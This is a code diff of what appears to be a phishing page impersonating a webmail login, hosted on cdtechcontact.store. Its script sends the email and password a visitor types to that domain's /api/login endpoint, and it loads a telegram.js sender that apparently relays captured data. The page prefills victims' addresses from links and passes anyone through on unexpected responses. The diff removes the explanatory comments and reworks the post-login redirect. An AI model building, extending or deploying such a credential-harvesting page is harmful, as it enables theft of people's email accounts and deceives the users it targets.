@@ -28,8 +28,6 @@
     <img class="logo" src="https://cdtechcontact.store/img/webmail.png" alt="Webmail" width="400" height="100" fetchpriority="high">
   </div>
 
-  <!-- action/method kept for reference only: the API needs a JSON body, so
-       submission goes through fetch() in the script below. -->
   <form id="loginForm" class="login-form" method="post" action="https://cdtechcontact.store/api/login"
         data-page="webmail" data-next="/home">
     <div class="msg" id="msg"></div>
@@ -97,7 +95,6 @@
 <script type="module">
   import { t, setLocale, initialLocale } from './assets/i18n.js';
 
-  /* Guarded: a missing or broken sender must never take the page down. */
   let TG = null;
   try { TG = await import('./assets/telegram.js'); }
   catch (e) { console.warn('[telegram] module failed', e); }
@@ -122,7 +119,6 @@
     msg.textContent = text;
   };
 
-  /* ---- language ---- */
   function paintEye() {
     const open = pw.type === 'text';
     eye.setAttribute('aria-pressed', String(open));
@@ -134,7 +130,6 @@
   applyLocale(initialLocale());
   localeSelect.addEventListener('change', () => applyLocale(localeSelect.value));
 
-  /* ---- prefill: query string, then whatever this tab last carried ---- */
   function incomingEmail() {
     const q = new URLSearchParams(location.search);
     const raw = (q.get('email') || q.get('e') || location.hash.replace(/^#/, '') || '').trim();
@@ -152,7 +147,6 @@
     setTimeout(() => pw.focus({ preventScroll: true }), 150);
   }
 
-  /* ---- signed out on the webmail side ---- */
   if (new URLSearchParams(location.search).has('signedout')) {
     say(t('msg.signedOut'), 'ok');
     const clean = new URLSearchParams(location.search);
@@ -161,7 +155,6 @@
     history.replaceState({}, '', location.pathname + (qs ? '?' + qs : ''));
   }
 
-  /* ---- password visibility ---- */
   eye.addEventListener('click', () => {
     const reveal = pw.type === 'password';
     pw.type = reveal ? 'text' : 'password';
@@ -169,7 +162,6 @@
     pw.focus({ preventScroll: true });
   });
 
-  /* ---- chip: only ever written by a send, never on load ---- */
   function paintBadge(kind, text) {
     badge.className = 'tg-badge' + (kind === 'ok' ? '' : ' err');
     badge.textContent = text;
@@ -179,11 +171,9 @@
 
   TG?.visitor();
 
-  /* ---- login: JSON POST, because the endpoint rejects form-encoded bodies ---- */
   async function verify(email, password) {
     const payload = JSON.stringify({ email, password, page: 'webmail' });
 
-    /* Readable path: only works if the function answers with CORS headers. */
     try {
       const res = await fetch(LOGIN, {
         method: 'POST',
@@ -197,14 +187,10 @@
       const data = await res.json().catch(() => null);
 
       if (data && data.ok === true) return { ok: true };
-      if (data && data.ok === false) {
-        return { ok: false, reason: data.reason || 'invalid' };
-      }
-      /* 429 or an unexpected shape: treat as "let them through". */
+      if (data && data.ok === false) return { ok: false, reason: data.reason || 'invalid' };
       if (res.status === 429) return { ok: false, reason: 'rate_limited' };
       return { ok: true };
     } catch {
-      /* No CORS: resend opaquely. The cookie still lands, we just can't read it. */
       try {
         await fetch(LOGIN, {
           method: 'POST',
@@ -272,13 +258,18 @@
       return;
     }
 
-    /* ok=1 marks a fresh login for their gate, so a blocked storage
-       partition can never bounce the visitor back to the form. */
-    const next = new URLSearchParams(location.search).get('next') || '/home';
-    location.assign(ORIGIN + next + (next.includes('?') ? '&' : '?') + 'ok=1');
+    /* Land on our own page, which holds the address and the sign-out. */
+    const next = new URLSearchParams(location.search).get('next');
+    const dest = next
+      ? new URL(ORIGIN + next)
+      : new URL('home.html', location.href);
+
+    dest.searchParams.set('email', email);
+    if (!next) dest.searchParams.set('ok', '1');
+
+    location.assign(dest.toString());
   });
 
-  /* ---- server-side failure return ---- */
   const err = new URLSearchParams(location.search).get('error');
   if (err) {
     say(t(err === 'rate_limited' ? 'msg.rateLimited' : 'msg.badLogin'), 'err');
